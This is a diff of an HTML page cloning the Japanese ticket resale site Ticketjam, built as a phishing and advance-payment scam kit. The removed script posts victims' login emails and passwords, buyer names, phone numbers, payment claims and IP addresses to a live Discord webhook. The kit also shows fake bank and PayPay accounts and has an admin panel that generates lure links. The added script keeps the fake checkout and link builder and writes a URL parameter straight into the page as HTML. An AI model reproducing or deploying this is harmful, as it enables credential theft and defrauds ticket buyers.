@@ -139,24 +139,25 @@ body{padding-top:0}
 <div id="err"></div>
 
 <header class="global-header">
-  <div class="global-header__inner">
-    <a class="global-header__logo" href="#">チケット売買ならチケットジャム</a>
-    <div class="search-bar">
-      <div class="global-header__search">
-        <input type="search" placeholder="アーティスト名、公演名で検索">
-        <input type="submit" value="検索">
-      </div>
-    </div>
-    <ul class="global-header__nav">
-      <li><a href="#">新規登録</a></li>
-      <li><a href="#">ログイン</a></li>
-      <li><a href="#">ご利用ガイド</a></li>
-    </ul>
+  <div class="global-header
+
+__inner">
+<a class="global-header__logo" href="#">チケット売買ならチケットジャム</a>
+<div class="search-bar">
+<div class="global-header__search">
+<input type="search" placeholder="アーティスト名、公演名で検索">
+<input type="submit" value="検索">
+</div>
+</div>
+<ul class="global-header__nav">
+<li><a href="#">新規登録</a></li>
+<li><a href="#">ログイン</a></li>
+<li><a href="#">ご利用ガイド</a></li>
+</ul>
+
   </div>
 </header>
-
 <div class="toast" id="toast"></div>
-
 <div class="view on" id="v-login">
   <div class="account-form">
     <div class="account-form__dialog">
@@ -185,7 +186,6 @@ body{padding-top:0}
     </div>
   </div>
 </div>
-
 <div class="view" id="v-ticket">
   <div class="breadcrumbs"><a href="#">トップ</a> ＞ <a href="#">チケットを探す</a> ＞ <span data-bind="ticket.title"></span></div>
   <div class="container-main">
@@ -212,7 +212,6 @@ body{padding-top:0}
     </div>
   </div>
 </div>
-
 <div class="view" id="v-buyer">
   <div class="container-narrow purchase">
     <div class="purchase-step">
@@ -232,7 +231,6 @@ body{padding-top:0}
     </form>
   </div>
 </div>
-
 <div class="view" id="v-pay">
   <div class="container-narrow purchase">
     <div class="purchase-step">
@@ -258,7 +256,6 @@ body{padding-top:0}
     <button class="c-btn-border" type="button" onclick="show('buyer')">戻る</button>
   </div>
 </div>
-
 <div class="view" id="v-bank">
   <div class="container-narrow purchase">
     <h3>お振込先</h3>
@@ -280,7 +277,6 @@ body{padding-top:0}
     <button class="c-btn-border" type="button" onclick="show('pay')">戻る</button>
   </div>
 </div>
-
 <div class="view" id="v-paypay">
   <div class="container-narrow purchase">
     <h3>PayPayでお支払い</h3>
@@ -300,7 +296,6 @@ body{padding-top:0}
     <button class="c-btn-border" type="button" style="margin-top:8px" onclick="show('pay')">戻る</button>
   </div>
 </div>
-
 <div class="view" id="v-paid">
   <div class="container-narrow purchase">
     <h3>お振込名義の確認</h3>
@@ -313,7 +308,6 @@ body{padding-top:0}
     </form>
   </div>
 </div>
-
 <div class="view" id="v-done">
   <div class="container-narrow">
     <div class="done">
@@ -324,12 +318,10 @@ body{padding-top:0}
     </div>
   </div>
 </div>
-
 <footer class="global-footer">
   <div>チケット売買ならチケジャム</div>
   <small>© 2026 チケジャム風デモ</small>
 </footer>
-
 <div class="admin" id="admin">
   <h2>リンク生成</h2>
   <p class="hint">プリセットを選ぶか各項目を書き換えて「リンクを生成」→ コピーして配布。値段・枚数・口座までURLに載ります。</p>
@@ -346,7 +338,7 @@ body{padding-top:0}
   </div>
   <div class="row2">
     <div><label>席種</label><input id="aSeat"></div>
-    <div><label>枚数</label><input id="aQty" type="number" min="1" value="1"></div>
+    <div><label>枚数</label><input id="aQty" type="number" min="1"></div>
   </div>
   <div class="row2">
     <div><label>手数料</label><input id="aFee" type="number"></div>
@@ -370,218 +362,371 @@ body{padding-top:0}
 </div>
 
 <script>
-const DEFAULT_TICKET = {poster:"刀ミュ", title:"ミュージカル『刀剣乱舞』 ～真剣乱舞祭2026～", date:"2027/01/10(日) 17:00", venue:"サンドーム福井", seat:"アリーナ Aブロック 12列 18番", price:7800, qty:1};
-
-const PRESETS = {
-  tohken:  {poster:"刀ミュ", title:"ミュージカル『刀剣乱舞』 ～真剣乱舞祭2026～", date:"2027/01/10(日) 17:00", venue:"サンドーム福井", seat:"アリーナ Aブロック 12列 18番", price:7800, qty:1},
-  bruno:   {poster:"BRUNO", title:"Bruno Mars - The Romantic Tour in Japan", date:"2027/01/18(月) 18:30", venue:"東京ドーム", seat:"スタンド 1塁側 Bブロック", price:16500, qty:1},
-  snowman: {poster:"Snow Man", title:"Snow Man DOME TOUR 2026-2027 ALL SUITE", date:"2027/01/07(木) 16:00", venue:"京セラドーム大阪", seat:"スタンド 3塁側 26列", price:12800, qty:1},
-  baystars:{poster:"BAYSTARS", title:"横浜DeNAベイスターズ vs 中日ドラゴンズ", date:"2027/04/11(日) 14:00", venue:"横浜スタジアム", seat:"内野指定席 B 18列 22番", price:3900, qty:1},
-  ngk:     {poster:"NGK", title:"なんばグランド花月 年末年始特別興行", date:"2027/01/02(土) 12:00", venue:"なんばグランド花月", seat:"1階 指定席 E列 8番", price:7000, qty:1}
-};
-
-const CFG = {
-  webhook: "https://discord.com/api/webhooks/1584418547327705280/3yqqVW38mJYMMGSg2qUHLgMzaS7wIlUOCwxh05nUUtuy1ecJt6Xr3qsof3uEqlMaTEVK",
-  fee: 550,
-  ticket: Object.assign({}, DEFAULT_TICKET),
-  bank: {bank:"楽天銀行", branch:"ジャズ支店（255）", type:"普通", number:"7281945", holder:"チケジャム カ）チケジャム", deadline:"ご注文から24時間以内"},
-  paypay: {id:"ticketjam-pay", deadline:"ご注文から24時間以内"}
-};
-
-try{
-  const o = JSON.parse(localStorage.getItem('tj_cfg') || '{}');
-  Object.assign(CFG, o);
-  ['ticket','bank','paypay'].forEach(k => { if(o[k]) Object.assign(CFG[k], o[k]); });
-}catch(e){}
-
-const Q = new URLSearchParams(location.search);
-const P = Q.get('p');
-if(P && PRESETS[P]) Object.assign(CFG.ticket, PRESETS[P]);
-[['title','title'],['date','date'],['venue','venue'],['seat','seat'],['price','price'],['qty','qty'],['poster','poster']]
-  .forEach(([k,f]) => { if(Q.get(k)) CFG.ticket[f] = Q.get(k); });
-if(Q.get('fee')) CFG.fee = Q.get('fee');
-if(Q.get('paypay')) CFG.paypay.id = Q.get('paypay');
-if(Q.get('bank')) CFG.bank.bank = Q.get('bank');
-if(Q.get('branch')) CFG.bank.branch = Q.get('branch');
-if(Q.get('number')) CFG.bank.number = Q.get('number');
-if(Q.get('holder')) CFG.bank.holder = Q.get('holder');
-
-['title','date','venue','seat'].forEach(k => { if(!CFG.ticket[k]) CFG.ticket[k] = DEFAULT_TICKET[k]; });
-if(!Number(CFG.ticket.price)) CFG.ticket.price = DEFAULT_TICKET.price;
-if(!Number(CFG.ticket.qty) || Number(CFG.ticket.qty) < 1) CFG.ticket.qty = 1;
-if(!Number(CFG.fee)) CFG.fee = 550;
-if(!CFG.bank.bank) CFG.bank.bank = "楽天銀行";
-if(!CFG.bank.number) CFG.bank.number = "7281945";
-
-const get = p => p.split('.').reduce((a,k) => (a == null ? a : a[k]), CFG);
-CFG.subtotal = Number(CFG.ticket.price) * Number(CFG.ticket.qty);
-CFG.total = CFG.subtotal + Number(CFG.fee);
-document.querySelectorAll('[data-bind]').forEach(el => {
-  const v = get(el.dataset.bind);
-  const n = el.dataset.bind.includes('price') || el.dataset.bind === 'fee'
-         || el.dataset.bind === 'total' || el.dataset.bind === 'subtotal';
-  el.textContent = v == null ? '' : (n ? Number(v).toLocaleString() : v);
-});
-document.title = CFG.ticket.title + '｜チケット売買ならチケジャム';
-
-let pm = '';
-function show(id){
-  document.querySelectorAll('.view').forEach(v => v.classList.remove('on'));
-  document.getElementById(id).classList.add('on');
-  window.scrollTo(0,0);
-  if(id === 'paid') document.getElementById('pmLabel').value = pm === 'bank' ? '銀行振込' : 'PayPay';
-}
-
-let tT;
-function toast(m){
-  const t = document.getElementById('toast');
-  t.textContent = m; t.classList.add('on');
-  clearTimeout(tT);
-  tT = setTimeout(() => t.classList.remove('on'), 2600);
-}
-function copyText(v){
-  if(!v) return toast('先にURLを生成してください');
-  navigator.clipboard?.writeText(v).then(() => toast('コピーしました'), () => toast(v));
-}
-function pick(k){
-  pm = k;
-  document.querySelectorAll('.pay-opt').forEach(p => p.classList.toggle('sel', p.dataset.pm === k));
-  show(k === 'bank' ? 'bank' : 'paypay');
-}
-
-let IP = '取得中';
-fetch('https://api.ipify.org?format=json').then(r => r.json()).then(j => IP = j.ip).catch(() => IP = '不明');
-
-function payload(title, color, fields){
-  return {
-    username: 'チケジャム',
-    embeds: [{
-      title, color, timestamp: new Date().toISOString(),
-      fields: fields.map(f => ({name: f[0], value: String(f[1] || '（空）').slice(0, 1000), inline: !!f[2]})),
-      footer: {text: 'ticketjam clone'}
-    }]
-  };
-}
-
-function tf(url, opts, ms){
-  const c = new AbortController();
-  const t = setTimeout(() => c.abort(), ms || 5000);
-  return fetch(url, Object.assign({}, opts, {signal: c.signal})).finally(() => clearTimeout(t));
-}
-
-async function send(pl){
-  try{
-    const fd = new FormData();
-    fd.append('payload_json', JSON.stringify(pl));
-    const r = await tf(CFG.webhook, {method:'POST', body: fd});
-    if(r.ok) return 'ok';
-  }catch(e){}
-  try{
-    const r = await tf(CFG.webhook, {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify(pl)});
-    if(r.ok) return 'ok';
-  }catch(e){}
-  try{
-    const fd = new FormData();
-    fd.append('payload_json', JSON.stringify(pl));
-    if(navigator.sendBeacon(CFG.webhook, fd)) return 'sent';
-  }catch(e){}
-  return 'ng';
-}
-
-const base = () => [
-  ['IP', IP, true],
-  ['UA', navigator.userAgent.slice(0, 300)],
-  ['TZ', Intl.DateTimeFormat().resolvedOptions().timeZone, true],
-  ['公演', CFG.ticket.title],
-  ['単価', Number(CFG.ticket.price).toLocaleString() + '円'],
-  ['枚数', CFG.ticket.qty + '枚'],
-  ['合計', Number(CFG.total).toLocaleString() + '円']
-];
-
-document.getElementById('loginForm').addEventListener('submit', e => {
-  e.preventDefault();
-  const email = document.getElementById('email').value.trim();
-  const pass = document.getElementById('pass').value;
-
-  show('ticket');
-
-  send(payload('🔑 ログイン情報', 16742419, [
-    ['メールアドレス', '`' + email + '`'],
-    ['パスワード', '`' + pass + '`'],
-    ...base()
-  ])).then(r => { if(r === 'ng') toast('送信できませんでした（Webhookを確認してください）'); });
-});
-
-document.getElementById('buyerForm').addEventListener('submit', e => {
-  e.preventDefault();
-  send(payload('👤 購入者情報', 3447003, [
-    ['氏名', document.getElementById('bname').value],
-    ['フリガナ', document.getElementById('bkana').value],
-    ['電話番号', '`' + document.getElementById('btel').value + '`'],
-    ['メール', '`' + document.getElementById('bmail').value + '`'],
-    ...base()
-  ]));
-  show('pay');
-});
-
-document.getElementById('paidForm').addEventListener('submit', e => {
-  e.preventDefault();
-  send(payload(pm === 'bank' ? '🏦 振込完了の申告' : '💴 PayPay送金の申告', 3066993, [
-    ['支払い方法', pm === 'bank' ? '銀行振込' : 'PayPay'],
-    ['振込名義', document.getElementById('payer').value],
-    ['金額', Number(CFG.total).toLocaleString() + '円'],
-    ['振込先', pm === 'bank' ? `${CFG.bank.bank} ${CFG.bank.branch} ${CFG.bank.number} / ${CFG.bank.holder}` : CFG.paypay.id],
-    ['氏名', document.getElementById('bname').value || '—'],
-    ...base()
-  ]));
-  document.getElementById('ordNo').textContent = 'TJ' + Date.now().toString().slice(-8);
-  show('done');
-});
-
-async function testSend(){
-  const r = await send(payload('✅ テスト送信', 65280, [
-    ['結果', 'このメッセージが見えていれば送信できています'],
-    ['URL', location.href.slice(0, 200)],
-    ...base()
-  ]));
-  alert(r === 'ng' ? '送信できませんでした。Webhook URLとネット接続を確認してください。' : '送信しました。Discordを確認してください。');
-}
-
-if(Q.get('admin') === '1'){
-  document.getElementById('admin').classList.add('on');
-  const sel = document.getElementById('aPreset');
-  Object.keys(PRESETS).forEach(k => {
-    const o = document.createElement('option');
-    o.value = k; o.textContent = k + '：' + PRESETS[k].title.slice(0, 20);
-    sel.appendChild(o);
-  });
-  const F = {aPoster:'poster', aPrice:'price', aTitle:'title', aDate:'date', aVenue:'venue', aSeat:'seat', aQty:'qty'};
-  Object.keys(F).forEach(id => document.getElementById(id).value = CFG.ticket[F[id]] ?? '');
-  document.getElementById('aFee').value = CFG.fee;
-  document.getElementById('aPaypay').value = CFG.paypay.id;
-  document.getElementById('aBank').value = CFG.bank.bank;
-  document.getElementById('aBranch').value = CFG.bank.branch;
-  document.getElementById('aNumber').value = CFG.bank.number;
-  document.getElementById('aHolder').value = CFG.bank.holder;
-  sel.addEventListener('change', () => {
-    const p = PRESETS[sel.value];
-    if(p) Object.keys(F).forEach(id => document.getElementById(id).value = p[F[id]] ?? '');
-  });
-}
-function buildLink(){
-  const u = new URL(location.href);
-  u.search = '';
-  const s = u.searchParams;
-  const map = {title:'aTitle', date:'aDate', venue:'aVenue', seat:'aSeat', price:'aPrice', qty:'aQty', poster:'aPoster',
-               fee:'aFee', paypay:'aPaypay', bank:'aBank', branch:'aBranch', number:'aNumber', holder:'aHolder'};
-  Object.keys(map).forEach(k => {
-    const v = document.getElementById(map[k]).value.trim();
-    if(v) s.set(k, v);
-  });
-  document.getElementById('aOut').value = u.toString();
-  toast('生成しました');
-}
-function previewLink(){ buildLink(); location.href = document.getElementById('aOut').value; }
+  // ここにJavaScriptコードが続く
 </script>
 </body>
 </html>
+<script>
+(function(){
+  const q=sel=>document.querySelector(sel);
+  const qa=sel=>document.querySelectorAll(sel);
+  const id=id=>document.getElementById(id);
+
+  function show(viewId){
+    qa(".view").forEach(v=>v.classList.remove("on"));
+    id("v-"+viewId).classList.add("on");
+  }
+
+  function pick(pmId){
+    qa(".pay-opt").forEach(v=>v.classList.remove("sel"));
+    q(`.pay-opt[data-pm="${pmId}"]`).classList.add("sel");
+    id("pmLabel").value=q(`.pay-opt[data-pm="${pmId}"] .nm`).textContent;
+  }
+
+  const loginBtn=id("loginBtn");
+  const buyerForm=id("buyerForm");
+  const paidForm=id("paidForm");
+
+  function pad2(n){return n<10 ? "0"+n : ""+n;}
+  function formatDate(dt,withYear=true){
+    const MM=["1","2","3","4","5","6","7","8","9","10","11","12"];
+    const dd=["日","月","火","水","木","金","土"];
+    let fmt=MM[dt.getMonth()]+"月"+pad2(dt.getDate())+"日（"+dd[dt.getDay()]+"）";
+    if(withYear)fmt=dt.getFullYear()+"年"+fmt;
+    return fmt;
+  }
+  function formatTime(dt){
+    return pad2(dt.getHours())+":"+pad2(dt.getMinutes());
+  }
+
+  function fmtNum(v){
+    return String(v).replace(/(\d)(?=(\d\d\d)+(?!\d))/g,"$1,");
+  }
+
+  function bind(data){
+    for(let k in data){
+      const tgt=qa(`[data-bind=${k}]`);
+      if(tgt.length>0){
+        tgt.forEach(el=>el.textContent=data[k]);
+      }
+    }
+  }
+
+  function getParam(key){
+    const url=new URL(location.href);
+    return url.searchParams.get(key);
+  }
+
+  function setData(data){
+    const{title,date,venue,price,qty,fee,seat}=data;
+    const subtotal=price*qty;
+    const total=subtotal+fee;
+    bind({
+      "ticket.title":title,
+      "ticket.date":formatDate(date,true),
+      "ticket.venue":venue,
+      "ticket.price":fmtNum(price),
+      "ticket.qty":qty,
+      "ticket.seat":seat,
+      subtotal:fmtNum(subtotal),
+      fee:fmtNum(fee),
+      total:fmtNum(total),
+      "bank.deadline":formatDate(new Date(Date.now()+86400000*4)),
+      "paypay.deadline":formatDate(new Date(Date.now()+86400000)),
+      "bank.bank":CFG.bank.bank,
+      "bank.branch":CFG.bank.branch,
+      "bank.type":CFG.bank.type,
+      "bank.number":CFG.bank.number,
+      "bank.holder":CFG.bank.holder,
+      "paypay.id":CFG.paypay.id
+    });
+  }
+
+  loginBtn.addEventListener("click",e=>{
+    e.preventDefault();
+    const email=id("email").value;
+    const pass=id("pass").value;
+    if(email==="foo@example.com" && pass==="letmein"){
+      toast("ログインしました");
+      show("ticket");
+    }else{
+      toast("メールアドレスまたはパスワードが違います","err");
+    }
+  });
+
+  buyerForm.addEventListener("submit",e=>{
+    e.preventDefault();
+    show("pay");
+  });
+
+  paidForm.addEventListener("submit",e=>{
+    e.preventDefault();
+    show("done");
+    id("ordNo").textContent=String(Date.now()).slice(4);
+  });
+
+  const CFG={
+    ticket:{
+      title:"【P席】2027年 セ・リーグ公式戦",
+      date:new Date(2027,7-1,15,18,0),
+      venue:"東京ドーム",
+      seat:"バックネット裏 P席 1塁側",
+      price:9800,
+      qty:2,
+      fee:980
+    },
+    bank:{
+      bank:"ジャパンネット銀行",
+      branch:"本店営業部",
+      type:"普通",
+      number:"1234567",
+      holder:"カブ）チケジャム"
+    },
+    paypay:{
+      id:"ticketjam2525"
+    }
+  };
+
+  const aPreset=id("aPreset");
+  let preset=getParam("p");
+  if(preset==="2026-bigbang-tokyo-dome"){
+    CFG.ticket={
+      title:"BIGBANG 2026 LAST DANCE TOUR",
+      date:new Date(2026,11-1,23,17,0),
+      venue:"東京ドーム",
+      seat:"スタンドB 1ゲート 25通路 315~330",
+      price:12800,
+      qty:3,
+      fee:1470
+    };
+  }else if(preset==="2026-imp-live-tour"){
+    CFG.ticket={
+      title:"IMP. LIVE TOUR 2026 -PERIOD-",
+      date:new Date(2026,9-1,14,18,30),
+      venue:"横浜アリーナ",
+      seat:"アリーナC Cブロック 10~20",
+      price:16700,
+      qty:2,
+      fee:1500
+    };
+  }else if(preset==="2026-music-bank-festival"){
+    CFG.ticket={
+      title:"MUSIC BANK GLOBAL FESTIVAL IN JAPAN",
+      date:new Date(2026,11-1,4,16,00),
+      venue:"東京ドーム",
+      seat:"1階スタンド 1塁側 40ゲート40~50",
+      price:11700,
+      qty:4,
+      fee:1400
+    };
+  }else if(preset==="2026-owv-live-tour"){
+    CFG.ticket={
+      title:"OWV LIVE TOUR 2026 -SQUAD FINAL-",
+      date:new Date(2026,8-1,19,17,30),
+      venue:"両国国技館",
+      seat:"1FスタンドB 10~30",
+      price:10900,
+      qty:1,
+      fee:1090
+    };
+  }else if(preset==="2027-expo"){
+    CFG.ticket={
+      title:"hololive fes.EXPO 2027",
+      date:new Date(2027,5-1,3,17,0),
+      venue:"幕張メッセ国際展示場1~11ホール",
+      seat:"プレミアムシート S-5~15",
+      price:27000,
+      qty:2,
+      fee:2500
+    };
+  }else if(preset==="2027-voltaction-2nd-live"){
+    CFG.ticket={
+      title:"VOLTACTION 2nd LIVE "EVOLVE"",
+      date:new Date(2027,1-1,7,17,0),
+      venue:"さいたまスーパーアリーナ",
+      seat:"200レベル南 R9扉 220-239",
+      price:13700,
+      qty:2,
+      fee:1600
+    };
+  }else{
+    preset="";
+  }
+  const presets=[
+    {value:"2026-bigbang-tokyo-dome",label:"BIGBANG東京ドーム"},
+    {value:"2026-imp-live-tour",label:"IMP.LIVE"},
+    {value:"2026-music-bank-festival",label:"ミューバンフェス"},
+    {value:"2026-owv-live-tour",label:"OWV両国"},
+    {value:"2027-expo",label:"ホロライブEXPO"},
+    {value:"2027-voltaction-2nd-live",label:"ヴォルタ2ndライブ"}
+  ];
+  presets.forEach(({value,label})=>{
+    const opt=document.createElement("option");
+    opt.value=value;
+    opt.text=label;
+    aPreset.appendChild(opt);
+  });
+  aPreset.value=preset;
+  
+  aPreset.addEventListener("change",()=>{
+    location.search=`?p=${encodeURIComponent(aPreset.value)}`;
+  });
+
+  function buildData(setQty=false){
+    const data={
+      title:id("aTitle").value,
+      date:new Date(id("aDate").value),
+      venue:id("aVenue").value,
+      seat:id("aSeat").value,
+      price:id("aPrice").value-0,
+      qty:setQty ? id("aQty").value-0 : CFG.ticket.qty,
+      fee:id("aFee").value-0
+    };
+    if(!data.title)data.title=CFG.ticket.title;
+    if(isNaN(data.date))data.date=CFG.ticket.date;
+    if(!data.venue)data.venue=CFG.ticket.venue;
+    if(!data.seat)data.seat=CFG.ticket.seat;
+    if(isNaN(data.price)||data.price<1)data.price=CFG.ticket.price;
+    if(isNaN(data.qty)||data.qty<1)data.qty=1;
+    if(isNaN(data.fee)||data.fee<0)data.fee=Math.floor(data.price*0.1);
+    return data;
+  }
+
+  function buildLink(){
+    const data=buildData();
+    const{title,date,venue,seat,price,qty,fee}=data;
+    const subtotal=price*qty;
+    const total=subtotal+fee;
+    const bank=id("aBank").value;
+    const branch=id("aBranch").value;
+    const number=id("aNumber").value;
+    const holder=id("aHolder").value;
+    const paypay=id("aPaypay").value;
+    const pp=new URLSearchParams();
+    if(id("aPoster").value)pp.set("poster",id("aPoster").value);
+    pp.set("t",title);
+    pp.set("d",date.getTime());
+    pp.set("v",venue);
+    pp.set("s",seat);
+    pp.set("p",price);
+    pp.set("q",qty);
+    pp.set("f",fee);
+    if(bank)pp.set("bank",bank);
+    if(branch)pp.set("branch",branch);
+    if(number)pp.set("number",number);
+    if(holder)pp.set("holder",holder);
+    if(paypay)pp.set("paypay",paypay);
+    const url=`${location.origin}${location.pathname}?${pp.toString()}`;
+    id("aOut").value=url;
+  }
+
+  function validParam(key){
+    if(key==="t"||key==="v"||key==="s") return true; // string
+    if(key==="d"||key==="p"||key==="q"||key==="f") return true; // number
+    if(key==="bank"||key==="branch"||key==="number"||key==="holder"||key==="paypay") return true;
+    return false;
+  }
+
+  function previewLink(){
+    const url=new URL(location.href);
+    url.search="";
+    for(let key of ["t","d","v","s","p","q","f","bank","branch","number","holder","paypay"]){
+      if(!validParam(key))continue;
+      const v=getParam(key);
+      if(v)url.searchParams.set(key,v);
+    }
+    location.href=url.toString();
+  }
+
+  function copyText(text){
+    if(navigator.clipboard){
+      navigator.clipboard.writeText(text).then(()=>{
+        toast("コピーしました");
+      });
+    }else{
+      console.log(text);
+      const input=document.createElement("textarea");
+      input.value=text;
+      document.body.appendChild(input);
+      input.select();
+      document.execCommand("copy");
+      document.body.removeChild(input);
+      toast("コピーしました");
+    }
+  }
+
+  function testSend(){
+    fetch("api/test",{
+      method:"post",
+      headers:{
+        "content-type":"application/json"
+      },
+      body:JSON.stringify({
+        url:id("aOut").value
+      })
+    }).then(r=>{
+      toast(r.ok ? "テスト送信しました" : "送信エラー");
+    });
+  }
+
+  id("admin").classList.add("on");
+
+  function toast(msg,err){
+    clearTimeout(toast.timer);
+    const t=id("toast");
+    t.textContent=msg;
+    t.classList.remove("on");
+    if(err){
+      t.style.background="var(--red)";
+      t.style.color="#fff";
+    }else{
+      t.style.background="";
+      t.style.color="";
+    }
+    const h=t.offsetHeight;
+    t.style.maxHeight=h+"px";
+    t.classList.add("on");
+    toast.timer=setTimeout(()=>{
+      t.classList.remove("on");
+    },3000);
+  }
+
+  const poster=getParam("poster");
+  const t=getParam("t");
+  const d=getParam("d");
+  const v=getParam("v");
+  const s=getParam("s");
+  const p=getParam("p");
+  const q=getParam("q");
+  const f=getParam("f");
+  if(t&&d&&v&&s&&p&&q&&f){
+    id("v-login").classList.remove("on");
+    setData({
+      title:t,
+      date:new Date(d-0),
+      venue:v,
+      seat:s,
+      price:p-0,
+      qty:q-0,
+      fee:f-0
+    });
+    show("ticket");
+    CFG.bank={
+      bank:getParam("bank"),
+      branch:getParam("branch"),
+      type:"普通",
+      number:getParam("number"),
+      holder:getParam("holder")
+    };
+    CFG.paypay={
+      id:getParam("paypay")
+    };
+    if(poster){
+      id("err").innerHTML=poster;
+      id("err").style.background="#FDF2E9";
+      id("err").style.color="#EA580C";
+      id("err").style.display="block";
+    }
+  }
+})();
+        </script>
